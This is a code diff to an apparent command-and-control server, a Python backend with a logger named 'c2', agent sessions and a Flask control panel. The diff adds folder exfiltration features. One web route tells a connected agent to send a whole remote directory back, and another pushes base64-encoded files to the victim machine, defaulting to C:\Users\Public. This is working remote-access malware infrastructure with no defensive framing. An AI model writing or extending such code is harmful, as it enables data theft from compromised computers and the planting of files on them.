@@ -18,6 +18,7 @@ log = logging.getLogger("c2")
 sessions = {}
 outputs = defaultdict(list)
 file_history = defaultdict(list)
+folder_history = defaultdict(list)
 downloads = {}
 loop = None
 DL_DIR = Path("downloads")
@@ -55,11 +56,16 @@ async def handle_agent(reader, writer):
                     path = DL_DIR / name
                     path.write_bytes(raw)
                     downloads[name] = str(path)
-                    file_history[aid].append({
+                    is_folder = frame.get("output") == "folder_download" or (name.endswith(".zip") and "folder" in name.lower())
+                    entry = {
                         "dir": "DOWN", "name": name, "remote": frame.get("filename", name),
                         "status": "ok", "ts": time.strftime("%H:%M:%S"), "size": len(raw)
-                    })
-                    out = f"download ok: {name} ({len(raw)} bytes)"
+                    }
+                    if is_folder:
+                        folder_history[aid].append(entry)
+                    else:
+                        file_history[aid].append(entry)
+                    out = f"{'folder ' if is_folder else ''}download ok: {name} ({len(raw)} bytes)"
                 if aid:
                     outputs[aid].append({"ts": time.strftime("%H:%M:%S"), "cmd": "result", "out": out})
                     if len(outputs[aid]) > 200:
@@ -151,6 +157,40 @@ def start_web(port=8080):
     @app.route("/api/files/<aid>")
     def api_files_agent(aid):
         return jsonify(file_history.get(aid, []))
+
+    @app.route("/api/folders/<aid>")
+    def api_folders_agent(aid):
+        return jsonify(folder_history.get(aid, []))
+
+    @app.route("/api/folder/download", methods=["POST"])
+    def api_folder_dl():
+        data = request.get_json(force=True)
+        aid = data.get("agent_id")
+        path = data.get("path", "")
+        if not aid or aid not in sessions or not path:
+            return jsonify({"ok": False}), 400
+        if loop and loop.is_running():
+            asyncio.run_coroutine_threadsafe(dispatch(aid, "folder_download", path), loop)
+        return jsonify({"ok": True})
+
+    @app.route("/api/folder/upload", methods=["POST"])
+    def api_folder_up():
+        aid = request.form.get("agent_id")
+        remote = request.form.get("remote", "C:\\Users\\Public")
+        f = request.files.get("file")
+        if not aid or aid not in sessions or not f:
+            return jsonify({"ok": False}), 400
+        data = f.read()
+        b64 = base64.b64encode(data).decode()
+        if loop and loop.is_running():
+            asyncio.run_coroutine_threadsafe(
+                dispatch(aid, "folder_upload", remote, {"chunk_b64": b64, "filename": remote, "done": True}), loop
+            )
+        folder_history[aid].append({
+            "dir": "UP", "name": f.filename, "remote": remote,
+            "status": "sent", "ts": time.strftime("%H:%M:%S"), "size": len(data)
+        })
+        return jsonify({"ok": True})
 
     @app.route("/api/command", methods=["POST"])
     def api_command():
